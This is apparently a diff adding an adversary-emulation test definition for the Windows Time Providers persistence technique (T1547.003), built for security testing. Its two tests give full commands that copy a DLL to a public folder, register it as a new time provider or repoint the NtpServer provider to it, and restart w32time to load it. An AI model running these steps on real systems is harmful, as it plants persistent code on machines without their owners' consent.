@@ -1,0 +1,19 @@
+{
+  "ID": "T1547.003",
+  "Title": "Time Providers",
+  "Description": "This technique establishes persistence by registering or modifying a Windows time provider DLL in the registry so that the malicious DLL is loaded by the W32Time service at startup.",
+  "atomic_tests": [
+    {
+      "title": "Create a new time provider",
+      "auto_generated_guid": "df1efab7-bc6d-4b88-8be9-91f55ae017aa",
+      "description": "Stops the w32time service, copies a malicious DLL to a public path, registers it as a new enabled time provider in the registry, and restarts the service to trigger DLL load.",
+      "command": "net stop w32time\nCopy-Item \"$PathToAtomicsFolder\\T1547.003\\bin\\AtomicTest.dll\" C:\\Users\\Public\\AtomicTest.dll\nreg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\W32Time\\TimeProviders\\AtomicTest\" /t REG_SZ /v \"DllName\" /d \"C:\\Users\\Public\\AtomicTest.dll\" /f\nreg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\W32Time\\TimeProviders\\AtomicTest\" /t REG_DWORD /v \"Enabled\" /d \"1\" /f\nreg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\W32Time\\TimeProviders\\AtomicTest\" /t REG_DWORD /v \"InputProvider\" /d \"1\" /f\nnet start w32time\n"
+    },
+    {
+      "title": "Edit an existing time provider",
+      "auto_generated_guid": "29e0afca-8d1d-471a-8d34-25512fc48315",
+      "description": "Stops the w32time service, copies a malicious DLL to a public path, repoints the existing NtpServer time provider registry key to that DLL, and restarts the service to trigger DLL load.",
+      "command": "net stop w32time\nCopy-Item \"$PathToAtomicsFolder\\T1547.003\\bin\\AtomicTest.dll\" C:\\Users\\Public\\AtomicTest.dll\nreg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\W32Time\\TimeProviders\\NtpServer\" /t REG_SZ /v \"DllName\" /d \"C:\\Users\\Public\\AtomicTest.dll\" /f\nreg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\W32Time\\TimeProviders\\NtpServer\" /t REG_DWORD /v \"Enabled\" /d \"1\" /f\nreg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\W32Time\\TimeProviders\\NtpServer\" /t REG_DWORD /v \"InputProvider\" /d \"1\" /f\nnet start w32time\n"
+    }
+  ]
+}
